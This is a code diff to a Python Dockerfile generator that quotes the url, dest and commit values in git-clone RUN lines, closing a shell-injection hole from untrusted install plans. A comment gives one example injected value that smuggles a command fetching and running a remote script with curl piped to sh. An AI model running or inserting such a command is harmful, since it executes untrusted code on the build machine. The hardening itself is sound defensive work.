@@ -640,10 +640,29 @@ def _plan_install_block(plan: dict, p: Probe) -> str:
         url = clone["url"]
         dest = clone["dest"]
         commit = clone.get("commit")
+        # Quoted, like the `git_clone` installation step below. These two
+        # branches render the same command from the same kind of data and
+        # only one of them was hardened; this one interpolated a url, a
+        # dest and a commit straight into a `RUN` line, so any shell
+        # metacharacter in an install plan became a command executed during
+        # `docker build`.
+        #
+        # The plan is generated from a repository the tool was pointed at,
+        # which is the whole point of the generator and also means its
+        # contents are not the operator's. A `dest` of
+        # `x; curl https://…/p.sh | sh` runs on the machine doing the build.
+        #
+        # `post_clone` below stays unquoted deliberately -- it is a shell
+        # command by definition, the same contract as the `shell` step kind,
+        # which says so in its own comment. That distinction is what makes
+        # the absence of quoting here an oversight rather than a choice.
         if commit:
-            lines.append(f"RUN git clone {url} {dest} && (cd {dest} && git checkout {commit})")
+            lines.append(
+                f"RUN git clone {shlex.quote(url)} {shlex.quote(dest)} "
+                f"&& (cd {shlex.quote(dest)} && git checkout {shlex.quote(commit)})"
+            )
         else:
-            lines.append(f"RUN git clone {url} {dest}")
+            lines.append(f"RUN git clone {shlex.quote(url)} {shlex.quote(dest)}")
         if clone.get("post_clone"):
             lines.append(f"RUN {clone['post_clone']}")
 
